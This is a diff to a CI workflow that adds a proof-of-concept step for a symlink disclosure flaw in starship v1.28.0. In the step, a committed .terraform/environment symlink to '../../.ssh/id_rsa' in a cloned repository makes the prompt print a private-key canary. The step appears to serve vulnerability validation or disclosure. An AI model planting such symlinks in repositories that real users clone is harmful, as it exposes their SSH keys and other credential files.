@@ -213,3 +213,29 @@ jobs:
           else
             echo "F2_BUILD_METADATA_SUFFIX=NOT_RENDERED"
           fi
+
+      # Validate the Terraform workspace symlink issue against an upstream
+      # released build and a symlink committed into a repository then cloned.
+      - name: F3 - released v1.28.0 clone-based relative symlink disclosure
+        shell: bash
+        run: |
+          set -eu
+          git clone --depth 1 --branch v1.28.0 https://github.com/starship/starship.git /tmp/starship-v128
+          cargo build --locked --release --manifest-path /tmp/starship-v128/Cargo.toml
+          bin=/tmp/starship-v128/target/release/starship
+          root=/tmp/f3-release
+          mkdir -p "$root/home/.ssh" "$root/attacker/.terraform"
+          printf 'F3_RELEASE_RELATIVE_SYMLINK_PRIVATE_KEY_CANARY\n' > "$root/home/.ssh/id_rsa"
+          git -C "$root/attacker" init -q
+          git -C "$root/attacker" config user.email poc@example.invalid
+          git -C "$root/attacker" config user.name poc
+          printf 'terraform {}\n' > "$root/attacker/main.tf"
+          ln -s '../../.ssh/id_rsa' "$root/attacker/.terraform/environment"
+          git -C "$root/attacker" add -f main.tf .terraform/environment
+          git -C "$root/attacker" commit -qm 'add Terraform workspace metadata symlink'
+          git clone -q "$root/attacker" "$root/home/project"
+          cd "$root/home/project"
+          output=$(env -u TF_DATA_DIR -u TF_WORKSPACE "$bin" module terraform 2>&1)
+          printf '%s\\n' "$output"
+          printf '%s' "$output" | grep -q 'F3_RELEASE_RELATIVE_SYMLINK_PRIVATE_KEY_CANARY'
+          echo "F3_V128_CLONED_RELATIVE_SYMLINK=EXTERNAL_HOME_FILE_RENDERED"
